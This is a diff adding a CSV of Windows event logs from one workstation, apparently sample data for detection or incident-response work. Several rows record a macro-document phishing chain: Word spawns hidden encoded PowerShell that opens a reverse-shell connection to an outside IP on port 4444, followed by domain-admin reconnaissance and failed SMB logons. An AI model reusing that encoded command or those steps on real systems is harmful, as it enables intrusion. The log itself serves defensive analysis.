@@ -1,0 +1,12 @@
+timestamp,host,user,event_id,process_name,parent_process,command_line,dest_ip,dest_port,status
+2026-12-10T08:01:12Z,WIN11-FIN-04,SYSTEM,4688,powershell.exe,services.exe,"powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\ProgramData\IT_Admin\health_check.ps1",10.10.1.5,443,Success
+2026-12-10T08:05:44Z,WIN11-FIN-04,m.santos,4624,winlogon.exe,smss.exe,"Logon Type 2 - Interactive",127.0.0.1,0,Success
+2026-12-10T08:15:02Z,WIN11-FIN-04,SYSTEM,4688,powershell.exe,svchost.exe,"powershell.exe -Command Get-WindowsUpdateLog",10.10.1.8,443,Success
+2026-12-10T09:12:19Z,WIN11-FIN-04,m.santos,4688,OUTLOOK.EXE,explorer.exe,"C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE",52.96.165.130,443,Success
+2026-12-10T09:14:05Z,WIN11-FIN-04,m.santos,4688,WINWORD.EXE,OUTLOOK.EXE,"C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE Invoice_Q4_Urgent.docm",0.0.0.0,0,Success
+2026-12-10T09:14:11Z,WIN11-FIN-04,m.santos,4688,powershell.exe,WINWORD.EXE,"powershell.exe -nop -w hidden -enc JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAEMAUABDAGwAaQBlAG4AdAAoACcAMQA4ADUALgAyADIAMAAuADEAMAAxAC4ANAA1ACcALAA0ADQANAA0ACkA",185.220.101.45,4444,Success
+2026-12-10T09:14:18Z,WIN11-FIN-04,m.santos,4688,whoami.exe,powershell.exe,"whoami /all",0.0.0.0,0,Success
+2026-12-10T09:14:25Z,WIN11-FIN-04,m.santos,4688,net.exe,powershell.exe,"net group ""Domain Admins"" /domain",10.10.1.2,389,Success
+2026-12-10T09:15:10Z,WIN11-FIN-04,m.santos,4625,lsass.exe,svchost.exe,"Logon Type 3 - SMB Failed Auth to WIN11-HR-02",10.10.2.19,445,Failure
+2026-12-10T09:15:12Z,WIN11-FIN-04,m.santos,4625,lsass.exe,svchost.exe,"Logon Type 3 - SMB Failed Auth to WIN11-HR-02",10.10.2.19,445,Failure
+2026-12-10T09:30:00Z,WIN11-FIN-04,SYSTEM,4688,powershell.exe,services.exe,"powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\ProgramData\IT_Admin\backup_sync.ps1",10.10.1.10,445,Success
